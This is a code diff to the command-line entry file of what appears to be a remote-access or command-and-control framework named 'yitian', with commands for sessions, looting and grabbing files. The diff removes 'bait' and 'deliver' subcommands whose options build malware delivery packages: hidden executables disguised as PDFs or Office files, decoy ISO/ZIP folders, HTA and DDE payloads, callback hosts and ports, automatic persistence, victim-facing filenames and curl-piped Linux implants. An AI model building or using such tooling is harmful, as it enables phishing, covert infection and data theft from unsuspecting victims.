@@ -2,7 +2,7 @@
 """yitian 服务端命令行入口（1.0.7：公共客户端/子命令拆到 cli_common.py / cli_commands.py）。"""
 from .cli_common import *  # noqa: F401,F403
 from .cli_common import _mask_secret  # noqa: F401
-from .cli_commands import (cmd_gen, cmd_bait, delivery_kinds, cmd_deliver, cmd_packs, cmd_extend, cmd_sessions, cmd_task, _wait_task, cmd_result, ApiBridge, _mk_server, _require_session, cmd_pull, cmd_push, cmd_grab, cmd_collect, cmd_loot, _human, cmd_watch, cmd_console)  # noqa: F401
+from .cli_commands import (cmd_gen, cmd_packs, cmd_extend, cmd_sessions, cmd_task, _wait_task, cmd_result, ApiBridge, _mk_server, _require_session, cmd_pull, cmd_push, cmd_grab, cmd_collect, cmd_loot, _human, cmd_watch, cmd_console)  # noqa: F401
 from .cli_extra import cmd_update, cmd_profile, cmd_config, cmd_xfer, cmd_term, cmd_desk  # noqa: E402,F401
 
 
@@ -226,64 +226,6 @@ def main(argv=None):
     gp.add_argument("--auto-ops", choices=["on", "off"], default=None)
     gp.add_argument("--auto-ops-level", choices=["full", "safe", "adaptive"], default=None)
     gp.set_defaults(func=cmd_gen)
-
-    bp = sub.add_parser("bait", help="一条命令产出成品投递包（文档伪装 + 隐藏 exe + 快捷方式）")
-    bp.add_argument("--host", default=None,
-                    help="团队服务器域名或 IP，不填用配置里的 default_payload_host")
-    bp.add_argument("--port", type=int, default=None,
-                    help="回连端口，不填用配置里的 tcp_port（默认 8443）")
-    bp.add_argument("--transport", default="tcp",
-                    choices=["tcp", "http", "https", "dns"])
-    bp.add_argument("--mode", default="session", choices=["session", "beacon"])
-    bp.add_argument("--sleep", type=int, default=5)
-    bp.add_argument("--jitter", type=int, default=20)
-    bp.add_argument("--kind", default="pdf",
-                    choices=["pdf", "doc", "xls", "ppt", "txt", "csv", "rtf", "md",
-                             "img", "psd", "zip", "rar", "iso", "msi", "apk",
-                             "mp4", "mp3", "eml", "html", "folder"],
-                    help="伪装成哪类文件（决定图标与扩展名）")
-    bp.add_argument("--name", help="样本内部名（默认随机）")
-    bp.add_argument("--name-display", help="受害者看到的文件名（默认从名字池随机）")
-    bp.add_argument("--out", help="输出目录（默认当前目录）")
-    bp.add_argument("--cache-dir", help="存放真身的隐藏子目录名（默认随机 .cache_xxxx）")
-    bp.add_argument("--dns-domain")
-    bp.add_argument("--relay-port", type=int, default=0)
-    bp.add_argument("--no-persist", action="store_true",
-                    help="不自动安装持久化（默认安装）")
-    bp.set_defaults(func=cmd_bait)
-
-    dp = sub.add_parser("deliver",
-                        help="生成特殊投递文件（19 种，见 delivery.KINDS）")
-    dp.add_argument("--kind", default="hta", choices=sorted(delivery_kinds()),
-                    help="投递形态")
-    dp.add_argument("--exe", default=None, help="现成载荷 exe（不给则需 --host 现场编译）")
-    dp.add_argument("--host", default=None, help="团队服务器地址（现场编译载荷时必填）")
-    dp.add_argument("--port", type=int, default=None,
-                    help="回连端口，不填用配置里的 tcp_port（默认 8443）")
-    dp.add_argument("--transport", default="tcp",
-                    choices=["tcp", "http", "https", "dns"])
-    dp.add_argument("--mode", default="beacon", choices=["session", "beacon"])
-    dp.add_argument("--sleep", type=int, default=5)
-    dp.add_argument("--jitter", type=int, default=20)
-    dp.add_argument("--lang", default="cs", choices=["cs", "linux"],
-                    help="现场编译时用哪种植入体（默认 cs，加壳约 156KB；"
-                         "linux 产出单 .py，供 curl|python3 投递）")
-    dp.add_argument("--lite", action="store_true",
-                    help="预留参数（当前两条轨都不再区分 lite 形态）")
-    dp.add_argument("--name", help="样本内部名（默认随机）")
-    dp.add_argument("--name-display", help="受害者看到的文件名（不含扩展名）")
-    dp.add_argument("--out", help="输出目录（默认当前目录）")
-    dp.add_argument("--dns-domain")
-    dp.add_argument("--vol", default=None, help="iso/img/zip 卷标（默认 DATA）")
-    dp.add_argument("--decoy", default=None, help="iso/img/zip 诱饵目录名（默认 资料）")
-    dp.add_argument("--bait", default=None,
-                    help="诱饵真文件（合同/发票/图片），原样放进 iso/img/zip 的诱饵目录")
-    dp.add_argument("--icon-kind", default="folder",
-                    help="iso 内图标类型（folder/pdf/doc/zip…，见 bait.KINDS）")
-    dp.add_argument("--unc", default=None, help="url/reg 形态指向的 UNC / 绝对路径")
-    dp.add_argument("--cmd", default=None, help="docm 形态的 DDE 命令（默认拉起载荷）")
-    dp.add_argument("--title", default=None, help="hta/htm 形态的窗口标题")
-    dp.set_defaults(func=cmd_deliver)
 
     lp = sub.add_parser("sessions", help="列出会话")
     lp.set_defaults(func=cmd_sessions)
